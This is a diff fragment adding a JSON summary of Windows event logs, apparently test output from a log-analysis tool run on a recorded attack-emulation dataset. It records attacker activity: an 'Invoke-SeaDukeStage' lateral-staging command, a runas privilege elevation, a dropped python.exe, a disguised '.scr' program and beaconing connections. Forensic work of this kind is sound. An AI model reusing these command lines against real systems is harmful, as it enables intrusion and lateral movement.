+     "Shows": "C:\\windows\\system32\\WindowsPowerShell\\v1.0\\powershell.exe deleted C:\\Users\\pbeesly\\AppData\\Roaming\\OfficeSupplies.7z"
+    },
+    {
+     "FileId": "98a073140860560d",
+     "EventIndex": 90530,
+     "TimeCreated": "2020-05-02T03:09:25.812Z",
+     "Computer": "NASHUA.dmevals.local",
+     "EventID": 1,
+     "EventRecordID": 346370,
+     "Shows": "C:\\Windows\\System32\\svchost.exe started: C:\\windows\\system32\\wsmprovhost.exe -Embedding"
+    },
+    {
+     "FileId": "98a073140860560d",
+     "EventIndex": 91931,
+     "TimeCreated": "2020-05-02T03:10:23.348Z",
+     "Computer": "SCRANTON.dmevals.local",
+     "EventID": 4104,
+     "EventRecordID": 12659,
+     "Shows": "Invoke-SeaDukeStage -ComputerName NASHUA"
+    },
+    {
+     "FileId": "98a073140860560d",
+     "EventIndex": 92490,
+     "TimeCreated": "2020-05-02T03:10:25.530Z",
+     "Computer": "NASHUA.dmevals.local",
+     "EventID": 11,
+     "EventRecordID": 347064,
+     "Shows": "System wrote C:\\Windows\\Temp\\python.exe"
+    },
+    {
+     "FileId": "98a073140860560d",
+     "EventIndex": 183717,
+     "TimeCreated": "2020-05-02T03:22:04.020Z",
+     "Computer": "SCRANTON.dmevals.local",
+     "EventID": 1,
+     "EventRecordID": 437281,
+     "Shows": "C:\\Windows\\explorer.exe started: C:\\windows\\system32\\cmd.exe /c \"\"C:\\Windows\\System32\\hostui.bat\" \""
+    },
+    {
+     "FileId": "98a073140860560d",
+     "EventIndex": 183899,
+     "TimeCreated": "2020-05-02T03:22:05.081Z",
+     "Computer": "SCRANTON.dmevals.local",
+     "EventID": 1,
+     "EventRecordID": 437463,
+     "Shows": "C:\\Windows\\System32\\cmd.exe started: powershell.exe  -c \"Start-Process C:\\Windows\\System32\\hostui.exe -verb runas\""
+    },
+    {
+     "FileId": "98a073140860560d",
+     "EventIndex": 185072,
+     "TimeCreated": "2020-05-02T03:22:07.509Z",
+     "Computer": "SCRANTON.dmevals.local",
+     "EventID": 1,
+     "EventRecordID": 438623,
+     "Shows": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe started: \"C:\\Windows\\System32\\hostui.exe\" "
+    }
+   ]
+  },
+  "bits": {
+   "sha256": "e0d8a99ca30347b90dcc1965e276aee2076ac0b3144d4981eb9c156398fcdf67",
+   "rows": [
+    {
+     "FileId": "98a073140860560d",
+     "EventIndex": 132748,
+     "TimeCreated": "2020-05-02T03:20:00.678Z",
+     "Computer": "SCRANTON.dmevals.local",
+     "EventID": 306,
+     "EventRecordID": 43,
+     "Shows": "BITS client event 306"
+    }
+   ]
+  },
+  "files": {
+   "sha256": "88e6790e15b2dac0ac846265ed23e10a8794c2441a659c2762faeec23bb098ec",
+   "rows": [
+    {
+     "FileId": "98a073140860560d",
+     "Events": 196081,
+     "First": "2020-05-02T02:55:26.493Z",
+     "Last": "2020-05-02T03:28:20.170Z",
+     "OddDates": 0,
+     "BitsEvents": 1
+    }
+   ]
+  },
+  "network": {
+   "sha256": "ce80a265e761a11154761e2c30909e23a4644aedf63cd4ce5a9333261fe9f4a8",
+   "rows": [
+    {
+     "Computer": "SCRANTON.dmevals.local",
+     "Program": "\u00e2\u20ac\u00aecod.3aka3.scr",
+     "To": "192.168.0.5",
+     "Port": "1234",
+     "Connections": 1,
+     "First": "2020-05-02T02:56:02.783Z",
+     "Last": "2020-05-02T02:56:02.783Z"
+    },
+    {
+     "Computer": "SCRANTON.dmevals.local",
+     "Program": "powershell.exe",
+     "To": "192.168.0.5",
+     "Port": "443",
+     "Connections": 2,
+     "First": "2020-05-02T02:58:48.298Z",
+     "Last": "2020-05-02T02:58:48.298Z"
+    },
+    {
+     "Computer": "SCRANTON.dmevals.local",
+     "Program": "powershell.exe",
+     "To": "192.168.0.4",
+     "Port": "80",
+     "Connections": 1,
+     "First": "2020-05-02T03:08:52.430Z",
+     "Last": "2020-05-02T03:08:52.430Z"
+    },
+    {
+     "Computer": "SCRANTON.dmevals.local",
+     "Program": "powershell.exe",
+     "To": "10.0.0.4",
+     "Port": "389",
+     "Connections": 2,
+     "First": "2020-05-02T03:09:07.649Z",
+     "Last": "2020-05-02T03:09:07.650Z"
+    },
+    {
+     "Computer": "SCRANTON.dmevals.local",
+     "Program": "powershell.exe",
+     "To": "10.0.1.6",
+     "Port": "5985",
+     "Connections": 4,
+     "First": "2020-05-02T03:09:27.836Z",
+     "Last": "2020-05-02T03:09:33.128Z"
+    },
+    {
+     "Computer": "NASHUA.dmevals.local",
+     "Program": "python.exe",
+     "To": "192.168.0.4",
+     "Port": "8443",
+     "Connections": 348,
+     "First": "2020-05-02T03:15:07.668Z",
+     "Last": "2020-05-02T03:18:00.874Z"
+    },
+    {
+     "Computer": "SCRANTON.dmevals.local",
+     "Program": "powershell.exe",
+     "To": "192.168.0.4",
+     "Port": "443",
+     "Connections": 2,
+     "First": "2020-05-02T03:22:12.066Z",
+     "Last": "2020-05-02T03:22:12.067Z"
+    }
+   ]
+  },
+  "restart": {
+   "sha256": "98b3b8917e565bb6f6a67bd5f48563a04498ae4433d7b39979976dc4908ed4b8",
+   "rows": [
+    {
+     "FileId": "98a073140860560d",
+     "EventIndex": 119588,
+     "TimeCreated": "2020-05-02T03:18:32.234Z",
+     "Computer": "SCRANTON.dmevals.local",
+     "EventID": 1074,
+     "EventRecordID": 552,
+     "Shows": "restart requested"
+    },
+    {
+     "FileId": "98a073140860560d",
+     "EventIndex": 120544,
+     "TimeCreated": "2020-05-02T03:19:23.740Z",
+     "Computer": "SCRANTON.dmevals.local",
+     "EventID": 6006,
+     "EventRecordID": 555,
+     "Shows": "event log service stopped"
+    },
+    {
+     "FileId": "98a073140860560d",
+     "EventIndex": 120630,
+     "TimeCreated": "2020-05-02T03:19:23.768Z",
+     "Computer": "SCRANTON.dmevals.local",
+     "EventID": 12,
+     "EventRecordID": 565,
+     "Shows": "operating system started"
+    },
+    {
+     "FileId": "98a073140860560d",
+     "EventIndex": 120634,
+     "TimeCreated": "2020-05-02T03:19:23.769Z",
+     "Computer": "SCRANTON.dmevals.local",
+     "EventID": 6005,
+     "EventRecordID": 567,
+     "Shows": "event log service started"
+    }
+   ]
+  }
+ }
+}
